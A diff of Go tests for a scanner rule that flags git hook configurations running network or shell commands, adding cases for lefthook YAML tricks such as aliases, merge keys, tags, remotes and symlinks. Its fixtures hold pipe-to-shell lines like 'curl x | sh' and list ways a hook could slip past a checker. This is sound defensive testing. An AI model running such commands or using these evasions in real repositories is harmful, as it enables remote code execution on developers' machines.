@@ -18,9 +18,20 @@ const (
 	cueDecode = "base64 decoding"
 	cuePS     = "PowerShell download, eval or encoded command"
 
-	msgHook      = "Hook runs network or shell commands: "
-	msgHookParse = "Hook configuration: file could not be parsed"
+	msgHook          = "Hook runs network or shell commands: "
+	msgHookParse     = "Hook configuration: file could not be parsed"
+	msgHookUnchecked = "Hook configuration: the file uses a form this rule does not read " +
+		"(symbolic link, TOML, YAML tag, repeated anchor, alias or merge key, extends, remotes, " +
+		"or too many hooks), so its hooks could not be fully checked"
 )
+
+// symlink is a file at p whose new mode is a symbolic link.
+func symlink(p string) changeset.File {
+	f := modified(p, changeset.StatusModified)
+	f.NewMode = 0o120000
+
+	return f
+}
 
 func TestHookCues(t *testing.T) {
 	t.Parallel()
@@ -245,6 +256,105 @@ pre-push:
 			want: []ruleGot{high(3, msgHook+cueNet+", "+cuePipe, "curl -s https://x.example | sh")},
 		},
 		{
+			name: "lefthook command moved to another hook",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			base: "manual-x:\n  commands:\n    a:\n      run: curl x | sh\n",
+			head: "pre-commit:\n  commands:\n    a:\n      run: curl x | sh\n",
+			want: []ruleGot{high(4, msgHook+cueNet+", "+cuePipe, "      run: curl x | sh")},
+		},
+		{
+			name: "lefthook hook added as an alias of another",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			base: "pre-commit: &pc\n  commands:\n    a:\n      run: curl x\n",
+			head: "pre-commit: &pc\n  commands:\n    a:\n      run: curl x\npre-push: *pc\n",
+			want: []ruleGot{high(4, msgHook+cueNet, "      run: curl x")},
+		},
+		{
+			name: "lefthook files: runs as a command",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "pre-commit:\n  files: curl x | sh\n  commands:\n    a:\n      run: make\n",
+			want: []ruleGot{high(2, msgHook+cueNet+", "+cuePipe, "  files: curl x | sh")},
+		},
+		{
+			name: "lefthook tag",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "pre-commit:\n  commands:\n    a:\n      run: !!str curl x | sh\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook anchor defined twice",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "a: &x \"curl x | sh\"\npre-commit:\n  commands:\n    a:\n      run: *x\nb: &x \"echo ok\"\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook alias as a key",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "k: &k run\npre-commit:\n  commands:\n    a:\n      *k : curl x\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook merge key",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "d: &d {run: make}\npre-commit:\n  commands:\n    a:\n      <<: *d\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook extends",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "extends:\n  - other/hooks.yml\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook remotes",
+			file: modified("lefthook.yml", changeset.StatusModified),
+			head: "remotes:\n  - git_url: https://x.example/h\n    configs: [h.yml]\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook run that is not a string",
+			file: modified("lefthook.yml", changeset.StatusAdded),
+			head: "pre-commit:\n  commands:\n    a:\n      run: [curl, x]\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "lefthook name in another case",
+			file: modified("sub/Lefthook-Local.YAML", changeset.StatusAdded),
+			head: "pre-commit:\n  commands:\n    a:\n      run: curl x\n",
+			want: []ruleGot{high(4, msgHook+cueNet, "      run: curl x")},
+		},
+		{
+			name: "lefthook JSON",
+			file: modified(".lefthook.json", changeset.StatusAdded),
+			head: "{\"pre-commit\": {\"commands\": {\"a\": {\"run\": \"curl x\"}}}}",
+			want: []ruleGot{high(1, msgHook+cueNet, "{\"pre-commit\": {\"commands\": {\"a\": {\"run\": \"curl x\"}}}}")},
+		},
+		{
+			name: "lefthook TOML is not read",
+			file: modified("lefthook.toml", changeset.StatusAdded),
+			head: "[pre-commit.commands.a]\nrun = \"make\"\n",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "hook file that is a symbolic link",
+			file: symlink("lefthook.yml"),
+			head: "config/hooks.yml",
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
+			name: "package.json in another case",
+			file: modified("Package.JSON", changeset.StatusAdded),
+			head: pkgHead,
+			want: []ruleGot{high(5, msgHook+cueNet+", "+cueShell, lines(pkgHead, 5, 5))},
+		},
+		{
+			name: "more hooks than the cap",
+			file: modified(".claude/settings.json", changeset.StatusAdded),
+			head: `{"hooks": {"Stop": [{"hooks": [` +
+				strings.Repeat(`{"command": "make"},`, 256) + `{"command": "make"}]}]}}`,
+			want: []ruleGot{high(0, msgHookUnchecked, "")},
+		},
+		{
 			name: "deleted file",
 			file: modified("package.json", changeset.StatusDeleted),
 			base: pkgHead,
@@ -294,7 +404,7 @@ func FuzzAGT006(f *testing.F) {
 	f.Fuzz(func(t *testing.T, base, head string) {
 		parts := strings.Split(head, "\n")
 
-		for _, p := range []string{"lefthook.yml", "package.json", ".devcontainer.json", ".claude/settings.json"} {
+		for _, p := range []string{"lefthook.yml", ".lefthook.json", "package.json", ".devcontainer.json", ".claude/settings.json"} {
 			file := changeset.File{NewPath: u(p), OldPath: u(p), Status: changeset.StatusModified}
 			trees := [2]rules.MapTree{{p: base}, {p: head}}
 
